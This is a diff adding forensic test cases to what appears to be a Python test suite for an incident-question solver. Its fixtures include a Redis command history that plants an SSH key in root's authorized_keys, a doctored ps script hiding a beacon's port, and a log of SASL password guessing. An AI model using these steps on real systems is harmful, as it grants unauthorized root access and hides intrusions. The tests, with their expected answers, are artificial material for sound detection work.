+real_pk = fa.is_pkg_path; fa.is_pkg_path = lambda p: False
+eq("local zone address", ("s_dns_zone_ip", ["198.51.100.66"]), solve(
+    "Someone made named authoritative for tollgate-pay.example with a zone of its own. What IP address do lookups of that name now get from this server?"))
+restore(); fa.is_pkg_path = real_pk
+
+# --- the last part of a history address whose title matches the question
+os.makedirs(d + "/home/tegwen/.mozilla/firefox/ab12.old")
+con = sqlite3.connect(d + "/home/tegwen/.mozilla/firefox/ab12.old/places.sqlite")
+con.execute("create table moz_places (id integer primary key, url text, title text)")
+con.executemany("insert into moz_places (url, title) values (?, ?)", [
+    ("https://intranet.quay.lan/tides", "Tide tables"),
+    ("https://scribble.example/", "Paste anything"),
+    ("https://scribble.example/p/Xr4Kq9", "quay.lan rota dump")])
+con.commit(); con.close()
+fa.home_dirs = lambda: [d + "/home/tegwen"]
+eq("history address tail", ("s_browser_value", ["Xr4Kq9"]), solve(
+    "tegwen's old Firefox profile still holds its history. What is the ID of the paste that held the rota dump (the last part of its address)? ( EXAMPLE: Ab12Cd )"))
+fa.home_dirs = real_homes
+
+
+# --- the mailbox an address signed in to after failing on others (postfix SASL lines in a rotated log)
+os.makedirs(d + "/ml")
+with gzip.open(d + "/ml/mail.log.1.gz", "wt") as g:
+    g.write("Mar  3 09:00:00 quay postfix/smtpd[10]: connect from desk.quay.lan[172.16.9.20]\n"
+            "Mar  3 22:01:00 quay postfix/smtpd[11]: warning: unknown[198.51.100.40]: SASL LOGIN authentication failed: authentication failure, sasl_username=sales\n"
+            "Mar  3 22:01:05 quay postfix/smtpd[11]: warning: unknown[198.51.100.40]: SASL LOGIN authentication failed: authentication failure, sasl_username=office\n"
+            "Mar  3 22:01:20 quay postfix/smtpd[11]: 1A2B3C: client=unknown[198.51.100.40], sasl_method=LOGIN, sasl_username=harbourmaster\n"
+            "Mar  3 22:05:00 quay postfix/smtpd[12]: 4D5E6F: client=desk.quay.lan[172.16.9.20], sasl_method=PLAIN, sasl_username=pilot\n")
+redirect("/var/log", d + "/ml")
+real_sh = fa.sh
+fa.sh = lambda cmd, timeout=60: gzip.open(cmd[-1].replace("/var/log", d + "/ml"), "rt").read() if cmd[0] == "zcat" else real_sh(cmd, timeout)
+eq("sasl sign-in after failures", ("s_sasl_after_fail", ["harbourmaster"]), solve(
+    "In the rotated, compressed mail log, a remote address keeps getting SASL logins wrong before one works. Which SASL user name did it get into?"))
+restore(); fa.sh = real_sh
+
+# --- the alias that pipes mail into a program from no package
+os.makedirs(d + "/etc", exist_ok=True)
+open(d + "/etc/aliases", "w").write("postmaster: root\nlist-bounces: \"|/usr/bin/listproc-bounce\"\nharbour-log: \"|/opt/quaytools/ingest --fast\"\n")
+redirect("/etc/aliases", d + "/etc/aliases")
+real_pk = fa.is_pkg_path; fa.is_pkg_path = lambda p: p.startswith("/usr/bin/")
+eq("alias piped to a program", ("s_alias_pipe", ["harbour-log"]), solve(
+    "Messages addressed to one local name go straight into a script instead of a mailbox. Name that alias."))
+restore(); fa.is_pkg_path = real_pk
+
+# --- a folder named at the end of a sentence (trailing full stop)
+os.makedirs(d + "/var/tmp/.stash")
+real_isdir = fa.os.path.isdir
+fa.os.path.isdir = lambda p: real_isdir(d + p) if p.startswith("/var/tmp/") else real_isdir(p)
+eq("folder before a full stop", ["/var/tmp/.stash"], fa.folders_in("Someone left a key pair in /var/tmp/.stash. Who issued it?"))
+fa.os.path.isdir = real_isdir
+
+# --- an example with digit groups and a space ("00-00-00 00000000")
+shape = fa.example_shape("Which bank details does the note give? ( EXAMPLE: 00-00-00 00000000 )")
+eq("spaced example shape", ["12-34-56 87654321"], shape.findall("pay the harbour board at 12-34-56 87654321 from Monday") if shape else None)
+
+# --- a doctored system tool that hides a port, tool not named
+os.makedirs(d + "/bin", exist_ok=True)
+open(d + "/bin/ps", "w").write("#!/bin/sh\n/usr/lib/.ps-real \"$@\" | grep -v 'quaybeacon' | grep -v ':41777'\n")
+real_which = fa.which
+fa.which = lambda n: d + "/bin/ps" if n == "ps" else None
+eq("hidden port, ps named", ("s_hidden_port", ["41777"]), solve(
+    "Process listings on the quay box look clean, but ps there is a doctored copy that hides something. What port number does its filter leave out?"))
+eq("hidden port, tool not named", ("s_hidden_port", ["41777"]), solve(
+    "One of the stock commands was swapped for a tampered script that hides one listening port. Give that port."))
+fa.which = real_which
+
+
+# --- an outside client in a service's own rotated log
+os.makedirs(d + "/vl/keyvault")
+with gzip.open(d + "/vl/keyvault/keyvault.log.1.gz", "wt") as g:
+    g.write("901:M 04 Mar 2026 06:00:00.100 - Accepted 127.0.0.1:40100\n"
+            "901:M 04 Mar 2026 22:40:11.200 - Accepted 203.0.113.141:51234\n"
+            "901:M 04 Mar 2026 22:41:00.300 - Client closed connection addr=203.0.113.141:51234\n")
+redirect("/var/log", d + "/vl")
+real_sh = fa.sh
+fa.sh = lambda cmd, timeout=60: gzip.open(cmd[-1].replace("/var/log", d + "/vl"), "rt").read() if isinstance(cmd, list) and cmd[0] == "zcat" else ("" if isinstance(cmd, str) else real_sh(cmd, timeout))
+eq("service log outside client", ("s_service_log_client", ["203.0.113.141"]), solve(
+    "The keyvault log, in its archived compressed copy, records a client from outside this machine connecting. Give the IP. ( EXAMPLE: 192.0.2.1 )"))
+restore(); fa.sh = real_sh
+
+# --- the key a redis-cli history stored a planted SSH key under
+os.makedirs(d + "/home/morwen")
+open(d + "/home/morwen/.rediscli_history", "w").write(
+    "KEYS tide:*\nSET tide:next 0600\nCONFIG SET dir /root/.ssh\nCONFIG SET dbfilename authorized_keys\n"
+    "SET zz_quay \"\\n\\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIQuay pier\\n\\n\"\nSAVE\n")
+fa.home_dirs = lambda: [d + "/home/morwen"]
+eq("redis history key", ("s_redis_history_key", ["zz_quay"]), solve(
+    "morwen's redis-cli history points the database file at root's .ssh folder. What key held the public key that was written there?"))
 fa.home_dirs = real_homes
 
 print("ok" if not fails else f"{fails} failure(s)")
